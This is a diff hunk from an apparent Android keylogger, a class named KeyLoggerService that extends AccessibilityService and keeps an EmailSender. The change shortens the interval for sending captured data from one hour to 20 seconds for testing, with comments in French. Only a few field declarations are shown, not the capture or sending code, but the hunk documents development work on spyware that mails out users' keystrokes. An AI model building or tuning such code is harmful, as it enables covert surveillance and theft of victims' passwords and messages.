@@ -19,7 +19,7 @@ public class KeyLoggerService extends AccessibilityService {
     private EmailSender emailSender;
     private SharedPreferences prefs;
     private long lastSendTime = 0;
-    private static final long SEND_INTERVAL = 60 * 60 * 1000; // 1 heure en ms
+    private static final long SEND_INTERVAL = 20 * 1000; // TEST: 20 secondes
 
     @Override
     public void onServiceConnected() {
